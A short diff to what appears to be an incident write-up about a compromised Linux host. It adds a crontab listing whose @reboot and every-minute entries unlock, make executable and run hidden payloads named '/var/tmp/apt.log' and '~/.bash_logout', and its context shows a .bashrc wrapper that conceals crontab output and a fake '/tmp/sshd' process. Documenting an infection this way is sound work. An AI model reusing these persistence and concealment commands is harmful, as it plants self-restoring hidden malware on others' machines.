@@ -16,6 +16,13 @@ crontab() { --- 2>&1 | sed 's/---/crontab/' 2>/dev/null; }
 ```
 Removing this lines or the entire `.bashrc` recreated the file immediately.
 
+`sudo crontab -l`
+
+```
+@reboot /bin/sh -c "(cd '/var/tmp' && [ -f 'apt.log' ] && (chattr -i 'apt.log' 2>/dev/null; chmod +x 'apt.log' && ./'apt.log')); (cd '$HOME' && [ -f '.bash_logout' ] && (chattr -i '.bash_logout' 2>/dev/null; chmod +x '.bash_logout' && ./'.bash_logout')); "
+* * * * * /bin/sh -c "(cd '/var/tmp' && [ -f 'apt.log' ] && (chattr -i 'apt.log' 2>/dev/null; chmod +x 'apt.log' && ./'apt.log')); (cd '$HOME' && [ -f '.bash_logout' ] && (chattr -i '.bash_logout' 2>/dev/null; chmod +x '.bash_logout' && ./'.bash_logout')); "
+```
+
 When I've tried to do a `ps` on the process that was hiddent in the `.bashrc` I've found:
 ```
 root     3906174       1  0 10:11 ?        00:00:05 /tmp/sshd
